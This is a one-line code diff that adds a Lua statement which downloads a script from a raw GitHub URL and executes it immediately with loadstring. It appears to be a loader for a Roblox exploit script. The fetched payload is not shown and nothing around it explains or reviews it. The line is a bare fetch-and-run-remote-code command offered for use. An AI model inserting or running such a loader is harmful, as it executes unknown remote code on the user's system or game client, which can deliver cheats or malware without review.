@@ -1,0 +1,1 @@
+loadstring(Game:HttpGet("https://raw.githubusercontent.com/carlossano888-create/Jesus/refs/heads/main/onix.lua"))()
